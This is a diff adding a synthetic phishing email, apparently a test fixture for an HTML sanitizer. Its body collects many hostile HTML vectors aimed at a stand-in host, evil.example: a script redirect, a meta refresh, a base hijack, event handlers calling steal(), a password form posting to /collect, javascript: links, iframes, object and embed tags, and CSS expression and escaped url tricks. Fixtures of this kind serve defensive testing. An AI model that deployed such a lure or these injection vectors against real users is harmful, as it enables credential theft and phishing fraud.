@@ -1,0 +1,22 @@
+From: "Security Team" <security@examp1e-bank.example>
+To: victim@example.org
+Subject: Verify your account
+Date: Sat, 14 Dec 2024 03:00:00 +0000
+Message-ID: <phish@examp1e-bank.example>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head><script>document.location="https://evil.example/"</script>
+<meta http-equiv="refresh" content="0;url=https://evil.example/">
+<base href="https://evil.example/"></head>
+<body onload="steal()">
+<p style="color:red" onmouseover="steal()">Your account is locked.</p>
+<form action="https://evil.example/collect" method="post"><input type="password" name="pw"><button type="submit">Unlock</button></form>
+<iframe src="https://evil.example/frame">frames not supported</iframe>
+<a href="javascript:steal()">Click here</a> or <a href="https://evil.example/login">log in</a>.
+<img src="x" onerror="steal()">
+<svg onload="steal()"><image href="https://evil.example/svg.png"/></svg>
+<object data="https://evil.example/flash.swf"></object><embed src="https://evil.example/e.swf">
+<div style="background-image:url(&quot;https://evil.example/bg.png&quot;)">styled</div>
+<div style="width:expression(alert(1)); background:u\72l(https://evil.example/esc.png)">escaped</div>
+</body></html>
